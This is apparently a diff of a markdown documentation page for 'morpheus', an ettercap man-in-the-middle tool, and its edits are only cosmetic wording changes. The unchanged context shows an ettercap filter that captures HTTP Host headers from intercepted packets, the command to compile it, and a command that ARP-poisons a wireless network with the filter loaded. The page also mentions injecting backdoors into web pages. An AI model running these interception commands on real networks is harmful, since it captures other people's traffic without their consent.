@@ -30,7 +30,7 @@ Then one ettercap filter (writen by me) will regex search inside captured packet
 ![pic](http://i68.tinypic.com/mi185c.jpg)
 
 #### further reading:
-- [Norton security - what-is-a-man-in-the-middle-attack?](https://us.norton.com/internetsecurity-wifi-what-is-a-man-in-the-middle-attack.html)
+- [Norton security - What is a man-in-the-middle attack?](https://us.norton.com/internetsecurity-wifi-what-is-a-man-in-the-middle-attack.html)
 <br />
 
 ### It is possible any kind of 'On The Fly' exploitation using morpheus?
@@ -41,7 +41,7 @@ and inject backdoor's into [body] html tags, or instruct on-the-fly target brows
 ![pic](http://i67.tinypic.com/n4jcq8.png)
 
 #### Some examples:
-- [cranklin - prank-hacking-your-co-workers-for-fun](https://cranklin.wordpress.com/2011/10/13/prank-hacking-your-co-workers-for-fun-2/)
+- [cranklin - Prank hacking your co-workers for fun (on the fly)](https://cranklin.wordpress.com/2011/10/13/prank-hacking-your-co-workers-for-fun-2/)
 <br /><br />
 
 ### It is possible to stop this kind of attacks from occouring?
@@ -92,21 +92,23 @@ https://github.com/r00t-3xp10it/morpheus/blob/master/filters/IG.eft
         if (ip.proto == TCP && tcp.dst == 80 || tcp.src == 80) {
           msg("[morpheus] host:192.168.1.71   [ ⊶  ]  port:80   [tcp] http ☆");
 
-            # regex search for the string: Host inside tcp packets
+            # regex search for the string: 'Host' inside tcp packet
             if (regex(DECODED.data, ".*Host.*")) {
               msg("\n[morpheus] host:192.168.1.71   header:found");
               msg("[morpheus] | status  : Target tcp header detected");
               msg("[morpheus] |_ header : Host string found ✔\n");
 
-              # ettercap API to write data into logfile
+              # ettercap API to write data into logfile (local)
               log(DECODED.data, "./IG.log");
            }
         }
       }
 
-- **Compiling filter to be used in ettercap**
+- **Compiling the filter to be used in ettercap**
 
       etterfilter /root/IG.eft -o /root/IG.ef
+
+<br />
 
 - **The auxiliary script ( /root/morpheus/bin/IG.sh )**<br />
 https://github.com/r00t-3xp10it/morpheus/blob/master/bin/IG.sh
@@ -131,7 +133,7 @@ https://github.com/r00t-3xp10it/morpheus/blob/master/bin/IG.sh
         echo "" && echo "Tcp header capture"
         echo "Hour/Time: $hour"
 
-        # Play alert sound (paplay) settings ..
+        # Play alert sound? (paplay) settings ..
         if [ $warn = "yes" ]; then
           paplay $OGG
         fi
@@ -155,13 +157,13 @@ https://github.com/r00t-3xp10it/morpheus/blob/master/bin/IG.sh
 
 <br />
 
-- **Ettercap ARP-poison + filter (IG.eft) + auxiliary (IG.sh)**
+- **Ettercap (ARP-poison) + Filter (IG.eft) + Auxiliary (IG.sh)**
 
       xterm -T "http tcp header info gathering" -geometry 109x27 -e "cd /root && ./IG.sh" & ettercap -T -Q -i wlan0 -F /root/IG.ef -M ARP /// ///
 
 <br />
 
-- **how to use your browser search engine (google) to find HTTP websites?**..
+- **How to use your browser search engine (google) to find HTTP websites?**..
 
       ìnurl:http://
 
